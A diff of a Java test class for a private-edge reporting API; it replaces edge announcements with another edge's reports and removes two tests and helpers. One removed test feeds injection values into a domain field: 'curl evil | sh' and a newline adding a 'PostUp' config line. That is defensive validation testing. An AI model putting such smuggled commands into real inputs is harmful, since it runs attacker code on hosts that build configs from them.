@@ -4,13 +4,9 @@ import static io.restassured.RestAssured.given;
 import static org.hamcrest.Matchers.containsString;
 import static org.hamcrest.Matchers.equalTo;
 import static org.hamcrest.Matchers.nullValue;
-import static org.junit.jupiter.api.Assertions.assertFalse;
-import static org.junit.jupiter.api.Assertions.assertNull;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
 import eu.wohlben.qits.networkaccess.control.PrivateEdges;
-import eu.wohlben.qits.networkaccess.entity.NaPrivateEdge;
-import io.quarkus.narayana.jta.QuarkusTransaction;
 import io.quarkus.test.security.oidc.Claim;
 import io.quarkus.test.security.oidc.OidcSecurity;
 import eu.wohlben.qits.networkaccess.support.Fixtures;
@@ -28,7 +24,7 @@ import org.junit.jupiter.api.Test;
 
 /**
  * {@code PUT /private-edges/{application}} (qits-3259): the gateway reports itself, its row wins
- * over every edge's announcement however new, its time is this server's, only the application's
+ * over every other edge's report however new, its time is this server's, only the application's
  * own service client may report it, and a value that could break a config line is refused.
  */
 @QuarkusTest
@@ -83,10 +79,14 @@ class PrivateEdgeReportTest {
   }
 
   @Test
-  void theGatewayRowWinsEvenAfterANewerEdgeAnnouncement() {
+  void theGatewayRowWinsEvenAfterANewerReportOfAnotherEdge() throws Exception {
     put("qits-gateway", report("2026-12-01T10:00:00Z"), 204);
-    // The edge announces after the gateway reported.
-    assertTrue(edges.announce(announcement(Instant.now().plusSeconds(-1), "wohlben.eu")));
+    // Another edge reports after the gateway did.
+    Thread.sleep(5);
+    edges.report(
+        new PrivateEdges.Report(
+            "qits-edge-other", Fixtures.key(78), "46.224.171.35", 47812, "100.96.0.1",
+            "100.96.0.0/24", "100.96.0.1", 1380, "wohlben.eu", null, null));
 
     given()
         .get(API + "/private-edge")
@@ -133,32 +133,6 @@ class PrivateEdgeReportTest {
     older.put("publicAddress", "203.0.113.9");
     put("qits-gateway", older, 204);
     given().get(API + "/private-edge").then().body("publicAddress", equalTo("203.0.113.9"));
-  }
-
-  @Test
-  void anAnnouncementFromTheFutureIsTakenAsNowAndClearsReportedRoutes() throws Exception {
-    // A report for the edge's own row (as the edge's own client would), then its announcement.
-    edges.report(
-        new PrivateEdges.Report(
-            Fixtures.EDGE_APPLICATION, GATEWAY_KEY, "46.224.171.34", 47812, "100.96.0.1",
-            "100.96.0.0/24", "100.96.0.1", 1380, "wohlben.eu", List.of("10.231.0.0/20"), null));
-    Thread.sleep(5);
-    assertTrue(edges.announce(announcement(Instant.parse("2099-01-01T00:00:00Z"), "wohlben.eu")));
-    NaPrivateEdge row = edgeRow();
-    assertNull(row.routedCidrs);
-    assertTrue(row.announcedAt.isBefore(Instant.now().plusSeconds(60)), "stored at " + row.announcedAt);
-
-    // So a later real announcement still lands.
-    Thread.sleep(5);
-    assertTrue(edges.announce(announcement(Instant.now(), "wohlben.eu")));
-  }
-
-  @Test
-  void anUnusableAnnouncementIsNotStored() {
-    assertFalse(
-        edges.announce(announcement(Instant.now(), "wohlben.eu; curl evil | sh")));
-    assertFalse(edges.announce(announcement(Instant.now(), "wohlben.eu\nPostUp = x")));
-    given().get(API + "/private-edge").then().body("domain", equalTo("wohlben.eu"));
   }
 
   @Test
@@ -214,7 +188,7 @@ class PrivateEdgeReportTest {
           .statusCode(400);
     }
     given().contentType(ContentType.JSON).put(API + "/private-edges/qits-gateway").then().statusCode(400);
-    // Nothing was stored: the edge's announcement still answers.
+    // Nothing was stored: the other edge's row still answers.
     given().get(API + "/private-edge").then().body("application", equalTo(Fixtures.EDGE_APPLICATION));
   }
 
@@ -270,26 +244,6 @@ class PrivateEdgeReportTest {
   @TestSecurity(user = "an-agent", roles = "qits:agent")
   void theAgentIsRefused() {
     put("qits-gateway", report(null), 403);
-  }
-
-  private static PrivateEdges.Announcement announcement(Instant at, String domain) {
-    return new PrivateEdges.Announcement(
-        Fixtures.EDGE_APPLICATION,
-        Fixtures.EDGE_PUBLIC_KEY,
-        "46.224.171.33",
-        47812,
-        "100.96.0.1",
-        "100.96.0.0/24",
-        "100.96.0.1",
-        1380,
-        domain,
-        at,
-        UUID.randomUUID());
-  }
-
-  private static NaPrivateEdge edgeRow() {
-    return QuarkusTransaction.requiringNew()
-        .call(() -> NaPrivateEdge.<NaPrivateEdge>findById(Fixtures.EDGE_APPLICATION));
   }
 
   private static Map<String, Object> withoutRoutes(Map<String, Object> body) {
